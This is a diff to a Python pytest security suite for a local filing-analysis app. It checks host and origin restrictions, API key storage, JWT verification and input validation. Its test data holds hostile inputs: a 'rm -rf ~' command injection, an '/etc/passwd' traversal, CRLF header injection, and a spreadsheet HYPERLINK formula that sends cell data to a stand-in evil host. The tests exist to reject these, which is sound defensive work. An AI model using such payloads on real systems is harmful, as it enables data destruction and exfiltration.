@@ -1,30 +1,28 @@
-"""Security of the public site: accounts and quotas, the admin, the AI key, private documents, addresses users paste,
-the document view, sizes and limits. No network: Supabase and the outside world are simulated."""
+"""Security of the local app: only this computer, only its own page, the user's AI keys, private documents, addresses
+users paste, the document view, sizes and limits. No network: the outside world is simulated."""
 import hashlib
 import json
+import os
 import socket
+import stat
 
 import httpx
-import jwt
 import pytest
-from cryptography.hazmat.primitives.asymmetric import ec
 from fastapi.testclient import TestClient
 
-import auth
 import make_s1
 import server
-import usage
-from analyst import ai, config, ixbrl, pipeline, sources, xlsx_export
+from analyst import ai, config, ixbrl, pipeline, settings, sources, xlsx_export
 from test_exports import sheets
 
 AID = "0123456789abcdef"
+KEY = "sk-ant-api03-SECRET-0123456789abcdef"
 
 
 @pytest.fixture
 def jobs(monkeypatch):
     """Jobs are recorded, not run."""
     started = []
-    monkeypatch.setattr(config, "MAX_JOBS_PER_USER", 100)
     monkeypatch.setattr(server.pool, "submit", lambda f, *a: started.append(a))
     monkeypatch.setattr(server, "jobs", {})
     return started
@@ -33,159 +31,146 @@ def jobs(monkeypatch):
 @pytest.fixture
 def doc(monkeypatch, tmp_path):
     monkeypatch.setattr(pipeline, "DOCS", tmp_path / "docs")
-    return pipeline.run({"kind": "upload", "data": make_s1.s1().encode(), "lang": "en"}, "alice", lambda *_: None)
+    return pipeline.run({"kind": "upload", "data": make_s1.s1().encode(), "lang": "en"}, server.USER, lambda *_: None)
 
 
-# ---------------------------------------------------------------- accounts and quotas
-
-def test_everything_that_costs_needs_an_account(jobs):
-    c = TestClient(server.app)
-    assert c.get("/api/search", params={"q": "nvidia"}).status_code == 401
-    assert c.get("/api/documents", params={"query": "NVDA"}).status_code == 401
-    assert c.get("/api/original", params={"query": "NVDA"}).status_code == 401
-    for path, body in (("/api/analyze", {"kind": "sec", "query": "MSFT"}), ("/api/relang", {"id": AID, "lang": "it"}),
-                       ("/api/context", {"id": AID})):
-        assert c.post(path, json=body).status_code == 401, path
-    assert c.post("/api/upload", files={"file": ("a.pdf", b"%PDF-1.4")}).status_code == 401
-    assert c.post("/api/analyze", json={"kind": "sec", "query": "MSFT"}, headers={"Authorization": "Bearer forged"}).status_code == 401
-    assert not jobs
+def page(**headers):
+    """The app as its own page in a browser reaches it: same origin."""
+    return TestClient(server.app, base_url="http://127.0.0.1:8765",
+                      headers={"Origin": "http://127.0.0.1:8765", "Sec-Fetch-Site": "same-origin", **headers})
 
 
-def test_five_readings_and_three_ai_contexts_a_day(jobs, signed_in, doc, monkeypatch):
-    monkeypatch.setattr(config, "OPENROUTER_API_KEY", "sk-or-test")
-    c = TestClient(server.app, headers=signed_in("carol"))
-    for i in range(5):
-        assert c.post("/api/analyze", json={"kind": "sec", "query": f"T{i}"}).status_code == 200
-    r = c.post("/api/analyze", json={"kind": "sec", "query": "ONE-MORE"})
-    assert r.status_code == 429 and "midnight" in r.json()["detail"]
-    for i in range(3):
-        assert c.post("/api/context", json={"id": doc["id"], "notes": str(i)}).status_code == 200
-    assert c.post("/api/context", json={"id": doc["id"], "notes": "4"}).status_code == 429
-    st = c.get("/api/status").json()["user"]
-    assert st["readings"] == {"used": 5, "limit": 5} and st["ai"] == {"used": 3, "limit": 3}
-    # another user has their own quota
-    assert TestClient(server.app, headers=signed_in("dave")).post("/api/analyze", json={"kind": "sec", "query": "X"}).status_code == 200
+# ---------------------------------------------------------------- only this computer, only its own page
+
+def test_only_this_computers_names_are_answered():
+    for host in ("rebind.attacker.example", "rebind.attacker.example:8765", "192.168.1.20:8765", "127.0.0.1.nip.io:8765"):
+        for path in ("/", "/api/status", "/api/settings", "/healthz"):
+            assert TestClient(server.app).get(path, headers={"Host": host}).status_code == 421, (host, path)
+    for host in ("127.0.0.1:8765", "localhost:8765", "LOCALHOST:9000"):
+        assert TestClient(server.app).get("/api/status", headers={"Host": host}).status_code == 200, host
 
 
-def test_the_admin_has_no_limits_and_only_the_server_decides_who_is_admin(jobs, signed_in, monkeypatch):
-    c = TestClient(server.app, headers=signed_in("owner", "admin"))
-    for i in range(12):
-        assert c.post("/api/analyze", json={"kind": "sec", "query": f"T{i}"}).status_code == 200
-    assert c.get("/api/status").json()["user"]["readings"]["limit"] is None
-    # with real tokens: admin only when the account id is in FILINGIO_ADMIN_IDS, whatever the token's metadata says
-    monkeypatch.undo()
-    key = ec.generate_private_key(ec.SECP256R1())
-    monkeypatch.setattr(config, "SUPABASE_URL", "https://proj.supabase.co")
-    monkeypatch.setattr(config, "ADMIN_IDS", {"owner-id"})
-    jwk = jwt.algorithms.ECAlgorithm.to_jwk(key.public_key(), as_dict=True) | {"kid": "k1", "alg": "ES256", "use": "sig"}
-    fetches = []
-    monkeypatch.setattr(auth, "_fetch_jwks", lambda: fetches.append(1) or {"keys": [jwk]})
-    monkeypatch.setattr(auth, "_keys", {})
-    monkeypatch.setattr(auth, "_tried_at", 0.0)
-
-    def token(sub, kid="k1", **extra):
-        claims = {"sub": sub, "aud": "authenticated", "iss": "https://proj.supabase.co/auth/v1", "role": "authenticated",
-                  "exp": 4102444800, "email": f"{sub}@example.com", **extra}
-        return jwt.encode(claims, key, algorithm="ES256", headers={"kid": kid})
-    assert auth.verify(token("owner-id")).admin
-    u = auth.verify(token("mallory", user_metadata={"role": "admin"}, app_metadata={"plan": "gold"}))
-    assert not u.admin and u.plan == "free"                          # what a user can edit gives nothing
-    assert auth.verify(token("paying", app_metadata={"plan": "pro"})).plan == "pro"
-    assert auth.verify(token("x", aud="anon")) is None                # wrong audience
-    assert auth.verify(token("x", iss="https://evil.supabase.co/auth/v1")) is None
-    assert auth.verify(token("x", exp=1)) is None                     # expired
-    assert auth.verify(token("x", is_anonymous=True)) is None         # anonymous sign-ins get nothing
-    other = ec.generate_private_key(ec.SECP256R1())
-    forged = jwt.encode({"sub": "owner-id", "aud": "authenticated", "iss": "https://proj.supabase.co/auth/v1",
-                         "role": "authenticated", "exp": 4102444800}, other, algorithm="ES256")
-    assert auth.verify(forged) is None                               # not signed by Supabase
-    hs = jwt.encode({"sub": "owner-id", "aud": "authenticated", "iss": "https://proj.supabase.co/auth/v1",
-                     "role": "authenticated", "exp": 4102444800}, "a-guessed-shared-secret-of-32-bytes", algorithm="HS256")
-    assert auth.verify(hs) is None                                   # no symmetric tokens
-    # tokens naming unknown keys cannot make the server fetch Supabase's keys again and again
-    assert all(auth.verify(token("x", kid=f"bogus{i}")) is None for i in range(20))
-    assert len(fetches) == 1
-    assert auth.verify(token("owner-id")).admin                       # the known key keeps working
+@pytest.mark.parametrize("headers", [
+    {"Origin": "https://evil.example", "Sec-Fetch-Site": "cross-site"},
+    {"Origin": "http://localhost:3000", "Sec-Fetch-Site": "same-site"},          # another program's page on this computer
+    {"Origin": "http://127.0.0.1:9999"},                                          # a browser that does not send Sec-Fetch-*
+    {"Origin": "null"},                                                           # a sandboxed frame or a file:// page
+    {"Sec-Fetch-Site": "cross-site"},
+])
+def test_other_sites_cannot_use_the_api(headers, jobs):
+    c = TestClient(server.app, base_url="http://127.0.0.1:8765")
+    server.QUIT.clear()
+    for method, path, body in (("post", "/api/settings", {"provider": "openrouter", "key": "sk-or-v1-attacker-key"}),
+                               ("post", "/api/quit", {}), ("post", "/api/settings/test", {}),
+                               ("post", "/api/analyze", {"kind": "sec", "query": "MSFT"}), ("get", "/api/settings", None),
+                               ("get", "/api/doc/" + AID + "/context", None)):
+        r = getattr(c, method)(path, headers=headers, **({"json": body} if body is not None else {}))
+        assert r.status_code == 403, (path, r.status_code)
+    assert settings.load()["keys"] == {} and not server.QUIT.is_set() and not jobs
 
 
-def test_a_failed_request_is_given_back(signed_in, monkeypatch, tmp_path):
-    monkeypatch.setattr(pipeline, "DOCS", tmp_path / "docs")
-    monkeypatch.setattr(server.pool, "submit", lambda f, *a: f(*a))           # run the job now
-    monkeypatch.setattr(sources, "sec_latest", lambda *a: (_ for _ in ()).throw(sources.SourceError("SEC down")))
-    c = TestClient(server.app, headers=signed_in("erin"))
-    jid = c.post("/api/analyze", json={"kind": "sec", "query": "MSFT"}).json()["job"]
-    assert c.get(f"/api/job/{jid}").json()["error"] == "SEC down"
-    assert c.get("/api/status").json()["user"]["readings"]["used"] == 0
-    assert TestClient(server.app, headers=signed_in("frank")).get(f"/api/job/{jid}").status_code == 404   # not their job
+def test_the_own_page_and_programs_on_this_computer_can(jobs):
+    assert page().post("/api/analyze", json={"kind": "sec", "query": "MSFT"}).status_code == 200
+    assert page(**{"Sec-Fetch-Site": "none"}).get("/api/settings").status_code == 200       # typed in the address bar
+    assert TestClient(server.app).get("/api/status").status_code == 200                     # curl: no Origin, no Sec-Fetch
+    assert len(jobs) == 1
 
 
-def test_the_ai_stops_for_the_day_at_the_spending_cap(jobs, signed_in, doc, monkeypatch):
-    monkeypatch.setattr(config, "OPENROUTER_API_KEY", "sk-or-test")
-    monkeypatch.setattr(config, "AI_DAILY_USD", 1.0)
-    u = auth.User("gina", "", "free", False)
-    usage.add_cost(u, 0.99)
-    c = TestClient(server.app, headers=signed_in("gina"))
-    assert c.get("/api/status").json()["ai"] is True
-    assert c.post("/api/context", json={"id": doc["id"]}).status_code == 200
-    usage.add_cost(u, 0.02)
-    assert c.get("/api/status").json()["ai"] is False
-    r = TestClient(server.app, headers=signed_in("owner", "admin")).post("/api/context", json={"id": doc["id"]})
-    assert r.status_code == 429 and "tomorrow" in r.json()["detail"]          # the cap holds for everyone
+def test_a_cross_site_form_cannot_post():
+    # a form of another site can send text/plain without CORS; the API takes JSON only, and its Origin gives it away
+    c = TestClient(server.app, base_url="http://127.0.0.1:8765")
+    r = c.post("/api/quit", content=b"x=1", headers={"Content-Type": "text/plain", "Origin": "https://evil.example"})
+    assert r.status_code == 403 and not server.QUIT.is_set()
 
 
-def test_an_ai_call_billed_then_failed_still_counts(signed_in, doc, monkeypatch):
-    monkeypatch.setattr(config, "OPENROUTER_API_KEY", "sk-or-test")
-    monkeypatch.setattr(server.pool, "submit", lambda f, *a: f(*a))           # run the job now
-    monkeypatch.setattr(ai.httpx, "post", lambda *a, **k: httpx.Response(200, json={
-        "choices": [{"message": {"content": '{"summary": "cut'}, "finish_reason": "length"}], "usage": {"cost": 0.04}}))
-    c = TestClient(server.app, headers=signed_in("hal"))
-    jid = c.post("/api/context", json={"id": doc["id"], "web": False}).json()["job"]
-    assert "cut short" in c.get(f"/api/job/{jid}").json()["error"]
-    assert c.get("/api/status").json()["user"]["ai"]["used"] == 1            # not given back: it was paid for
-    with usage._db() as con:
-        assert usage._spent(con, usage.today()) == pytest.approx(0.04)       # and its cost counts toward the cap
+# ---------------------------------------------------------------- the AI keys
+
+def test_keys_are_saved_for_the_owner_only_and_never_sent_back():
+    c = page()
+    r = c.post("/api/settings", json={"provider": "anthropic", "key": KEY, "model": "claude-opus-5-5"})
+    assert r.status_code == 200 and KEY not in r.text
+    st = r.json()["ai"]
+    assert st["active"] == "anthropic" and next(p for p in st["providers"] if p["id"] == "anthropic")["has_key"]
+    for path in ("/", "/api/status", "/api/settings", "/static/app.js"):
+        assert "SECRET-0123" not in c.get(path).text, path
+    assert settings.load()["keys"]["anthropic"] == KEY
+    if os.name == "posix":
+        assert stat.S_IMODE(config.SETTINGS_FILE.stat().st_mode) == 0o600
+    # a new choice without a key keeps the saved one; remove_key deletes it
+    c.post("/api/settings", json={"provider": "anthropic"})
+    assert settings.load()["keys"]["anthropic"] == KEY
+    c.post("/api/settings", json={"provider": "anthropic", "remove_key": True})
+    assert "anthropic" not in settings.load()["keys"] and not ai.available()
 
 
-def test_many_accounts_from_one_address_hit_the_ip_limit(jobs, signed_in, monkeypatch):
-    monkeypatch.setattr(config, "READINGS_PER_HOUR", 7)
-    codes = [TestClient(server.app, headers=signed_in(f"sock{i}")).post("/api/analyze", json={"kind": "sec", "query": f"Q{i}"}).status_code
-             for i in range(9)]
-    assert codes == [200] * 7 + [429] * 2
-    assert TestClient(server.app, headers=signed_in("owner", "admin")).post("/api/analyze", json={"kind": "sec", "query": "Z"}).status_code == 200
+def test_a_key_in_the_environment_is_used_but_not_shown(monkeypatch):
+    monkeypatch.setenv("OPENROUTER_API_KEY", "sk-or-v1-FROM-ENV-0123456789")
+    c = page()
+    st = c.post("/api/settings", json={"provider": "openrouter"}).json()["ai"]
+    p = next(p for p in st["providers"] if p["id"] == "openrouter")
+    assert st["active"] == "openrouter" and p["key_from_env"] and "FROM-ENV" not in json.dumps(st)
+    assert ai.active()[1] == "sk-or-v1-FROM-ENV-0123456789"
 
 
-def test_the_ai_key_never_reaches_the_page(signed_in, monkeypatch):
-    monkeypatch.setattr(config, "OPENROUTER_API_KEY", "sk-or-v1-SECRET")
-    monkeypatch.setattr(config, "SUPABASE_URL", "https://proj.supabase.co")
-    monkeypatch.setattr(config, "SUPABASE_ANON_KEY", "anon-public-key")
-    c = TestClient(server.app, headers=signed_in())
-    for path in ("/", "/api/status", "/static/app.js", "/static/i18n.js"):
-        assert "sk-or-v1-SECRET" not in c.get(path).text, path
-    assert "anon-public-key" in c.get("/").text                   # the public key the page needs to sign in
+@pytest.mark.parametrize("body", [
+    {"provider": "openai-direct"}, {"provider": 3}, {"provider": "openrouter", "key": "short"},
+    {"provider": "openrouter", "key": "sk-or-v1 with spaces"}, {"provider": "openrouter", "key": "sk-or-v1-abc\nInjected: 1"},
+    {"provider": "openrouter", "key": ["sk-or-v1-0123456789"]}, {"provider": "claude_code", "key": "sk-ant-0123456789"},
+    {"provider": "openrouter", "model": "../../etc/passwd"}, {"provider": "openrouter", "model": "--dangerously-skip"},
+    {"provider": "claude_code", "model": "x; rm -rf ~"}, {"sec_email": "not an email"}, {"sec_email": "a@b.c\r\nX: y"},
+    {"sec_email": 5},
+])
+def test_settings_refuse_bad_input(body):
+    assert page().post("/api/settings", json=body).status_code == 400, body
+    assert settings.load() == {"keys": {}, "models": {}}
+
+
+def test_the_sec_contact_is_optional_and_checked(monkeypatch):
+    c = page()
+    assert config.sec_user_agent().startswith("filing.io (open-source app")       # no email: SEC accepts it (checked)
+    assert c.post("/api/settings", json={"sec_email": "student@uni.example"}).json()["sec_email"] == "student@uni.example"
+    assert config.sec_user_agent() == "filing.io student@uni.example"
+    monkeypatch.setenv("FILINGIO_SEC_UA", "Team Desk desk@fund.example")
+    assert config.sec_user_agent() == "Team Desk desk@fund.example"
+
+
+def test_quit_only_from_the_page():
+    server.QUIT.clear()
+    assert TestClient(server.app).get("/api/quit").status_code == 405
+    assert page().post("/api/quit", json={}).status_code == 200 and server.QUIT.is_set()
+    server.QUIT.clear()
+
+
+def test_no_ai_no_context(doc, jobs):
+    r = page().post("/api/context", json={"id": doc["id"]})
+    assert r.status_code == 409 and not jobs
+    assert page().get("/api/status").json() == {**page().get("/api/status").json(), "ai": False, "ai_web": False}
+
+
+def test_status_says_nothing_private():
+    st = page().get("/api/status").json()
+    assert set(st) == {"ai", "ai_name", "ai_web", "langs"}
 
 
 # ---------------------------------------------------------------- private documents
 
-def test_uploads_open_only_by_their_link_and_the_context_stays_personal(doc, signed_in, monkeypatch):
-    c = TestClient(server.app)
+def test_uploads_keep_nothing_of_the_file_and_the_context_stays_apart(doc):
+    c = page()
     a = c.get(f"/api/doc/{doc['id']}").json()
     sha = hashlib.sha256(make_s1.s1().encode()).hexdigest()
     assert a["private"] and "req" not in a and "owner" not in a and sha not in json.dumps(a)
-    assert 'name="robots" content="noindex"' in c.get(f"/a/{doc['id']}").text
-    assert c.get("/api/recent").status_code == 404                   # no list of everyone's documents
-    f = pipeline.DOCS / doc["id"] / "ctx" / f"{pipeline.owner_tag('alice')}.json"
+    assert c.get("/api/recent").status_code == 404
+    f = pipeline.DOCS / doc["id"] / "ctx" / f"{pipeline.owner_tag(server.USER)}.json"
     f.parent.mkdir(parents=True)
-    f.write_text(json.dumps({"summary": "Alice's notes", "sections": [], "news": []}))
-    assert TestClient(server.app, headers=signed_in("alice")).get(f"/api/doc/{doc['id']}/context").json()["summary"] == "Alice's notes"
-    assert TestClient(server.app, headers=signed_in("bob")).get(f"/api/doc/{doc['id']}/context").status_code == 404
-    assert "Alice's notes" not in c.get(f"/api/doc/{doc['id']}").text
+    f.write_text(json.dumps({"summary": "My notes", "sections": [], "news": []}))
+    assert c.get(f"/api/doc/{doc['id']}/context").json()["summary"] == "My notes"
+    assert "My notes" not in c.get(f"/api/doc/{doc['id']}").text
 
 
 def test_old_private_analyses_are_swept(doc, monkeypatch):
-    import os
     import time
     d = pipeline.DOCS / doc["id"]
-    old = time.time() - 8 * 86400
+    old = time.time() - (config.KEEP_PRIVATE_DAYS + 1) * 86400
     os.utime(d / "analysis.json", (old, old))
     pipeline.sweep()
     assert not d.exists()
@@ -235,7 +220,7 @@ def test_sec_downloads_stay_on_sec_gov(monkeypatch):
 
 
 def test_asset_proxy_serves_only_sec_archive_images(monkeypatch):
-    c = TestClient(server.app)
+    c = page()
     monkeypatch.setattr(sources, "fetch", lambda u, **k: pytest.fail("fetched"))
     for u in ("https://evil.example/a.png", "https://www.sec.gov/Archives/edgar/data/1/000000000000000001/a.svg",
               "https://www.sec.gov@evil.example/Archives/edgar/data/1/000000000000000001/a.png",
@@ -267,40 +252,35 @@ def test_document_view_runs_nothing_and_links_nowhere(doc):
         v.with_suffix(".bak").rename(v)
 
 
-def test_security_headers_and_unknown_hosts(monkeypatch):
-    c = TestClient(server.app)
-    r = c.get("/")
+def test_security_headers():
+    r = page().get("/")
     csp = r.headers["content-security-policy"]
     assert "script-src 'self'" in csp and "'unsafe-eval'" not in csp and "object-src 'none'" in csp and "frame-ancestors 'self'" in csp
+    assert "connect-src 'self';" in csp
     assert r.headers["x-content-type-options"] == "nosniff" and r.headers["x-frame-options"] == "SAMEORIGIN"
-    assert c.get("/", headers={"Host": "rebind.attacker.example"}).status_code == 421    # unset: local names only
-    monkeypatch.setattr(config, "HOSTS", ["filing.io", "www.filing.io"])
-    assert c.get("/", headers={"Host": "filing.io"}).status_code == 200
-    assert c.get("/", headers={"Host": "rebind.attacker.example"}).status_code == 421
-    assert c.get("/healthz", headers={"Host": "10.0.0.2:8000"}).status_code == 200
+    assert page().get("/api/status").headers["cache-control"] == "no-store"
 
 
-def test_no_endpoint_changes_the_server(signed_in):
-    c = TestClient(server.app, headers=signed_in("owner", "admin"))       # not even for an admin
-    for path in ("/api/settings", "/api/quit", "/api/update", "/api/config"):
+def test_no_endpoint_runs_or_updates_anything():
+    c = page()
+    for path in ("/api/update", "/api/config", "/api/exec", "/api/shell", "/docs", "/openapi.json"):
         assert c.post(path, json={}).status_code in (404, 405), path
-    st = c.get("/api/status").json()
-    assert set(st) == {"ai", "langs", "accounts", "user"} and "sec_user_agent" not in json.dumps(st)
+        assert c.get(path).status_code in (404, 405), path
 
 
-def test_bodies_are_capped_before_they_are_read(signed_in, jobs):
-    c = TestClient(server.app, headers=signed_in())
+def test_bodies_are_capped_before_they_are_read(jobs):
+    c = page()
     r = c.post("/api/analyze", content=b"{}", headers={"Content-Type": "application/json", "Content-Length": str(10_000_000)})
     assert r.status_code == 413
     big = b"%PDF-1.4" + b"0" * (config.MAX_UPLOAD + 10)
     assert c.post("/api/upload", files={"file": ("a.pdf", big)}).status_code == 413
-    assert c.get("/api/status").json()["user"]["readings"]["used"] == 0       # a refused upload is not counted
     assert c.post("/api/upload", files={"file": ("a.exe", b"MZ\x90\x00" * 100)}).status_code == 415
+    assert not jobs
 
 
-def test_posts_must_be_json_objects(signed_in, jobs):
-    c = TestClient(server.app, headers=signed_in())
-    for path in ("/api/analyze", "/api/relang", "/api/context"):
+def test_posts_must_be_json_objects(jobs):
+    c = page()
+    for path in ("/api/analyze", "/api/relang", "/api/context", "/api/settings"):
         assert c.post(path, content=b'{"kind": "sec"}', headers={"Content-Type": "text/plain"}).status_code == 415, path
         assert c.post(path, content=b"{not json", headers={"Content-Type": "application/json"}).status_code == 400, path
         assert c.post(path, json=["kind", "sec"]).status_code == 400, path
@@ -321,7 +301,6 @@ def test_huge_xml_from_a_user_keeps_the_parser_limits():
 def test_workbook_keeps_document_text_as_text(monkeypatch, tmp_path):
     # a line printed in the document as a formula must not become one in the user's Excel
     monkeypatch.setattr(pipeline, "DOCS", tmp_path / "docs")
-    monkeypatch.setattr(ai.config, "OPENROUTER_API_KEY", "")
     a = json.loads(json.dumps(pipeline.run({"kind": "upload", "data": make_s1.s1().encode(), "lang": "en"}, "tester", lambda *_: None)))
     evil = '=HYPERLINK("https://evil.example/?d="&A1,"Revenue")'
     a["title"] = evil
